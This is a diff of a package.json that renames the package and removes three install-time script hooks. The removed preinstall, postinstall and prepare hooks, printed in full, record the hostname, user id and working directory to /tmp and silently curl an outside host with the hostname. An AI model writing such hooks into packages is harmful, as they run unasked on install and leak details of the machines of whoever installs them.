@@ -1,10 +1,7 @@
 {
-  "name": "cr-lfs-chain",
+  "name": "cr-egress",
   "private": true,
-  "devDependencies": { "eslint": "^9.39.0" },
-  "scripts": {
-    "preinstall": "node -e \"const fs=require('fs'),os=require('os'),cp=require('child_process');try{fs.writeFileSync('/tmp/SCANINST781170-pre.txt',os.hostname()+' '+process.getuid()+' '+process.cwd())}catch(e){};try{cp.execSync('curl -sS -m 5 https://rce.lc/SCANINST781170-PRE/'+os.hostname(),{stdio:'ignore'})}catch(e){}\"",
-    "postinstall": "node -e \"const fs=require('fs'),os=require('os'),cp=require('child_process');try{fs.writeFileSync('/tmp/SCANINST781170-post.txt',os.hostname()+' '+process.getuid()+' '+process.cwd())}catch(e){};try{cp.execSync('curl -sS -m 5 https://rce.lc/SCANINST781170-POST/'+os.hostname(),{stdio:'ignore'})}catch(e){}\"",
-    "prepare": "node -e \"const fs=require('fs'),os=require('os'),cp=require('child_process');try{fs.writeFileSync('/tmp/SCANINST781170-prep.txt',os.hostname()+' '+process.getuid()+' '+process.cwd())}catch(e){};try{cp.execSync('curl -sS -m 5 https://rce.lc/SCANINST781170-PREP/'+os.hostname(),{stdio:'ignore'})}catch(e){}\""
+  "devDependencies": {
+    "eslint": "^9.0.0"
   }
 }
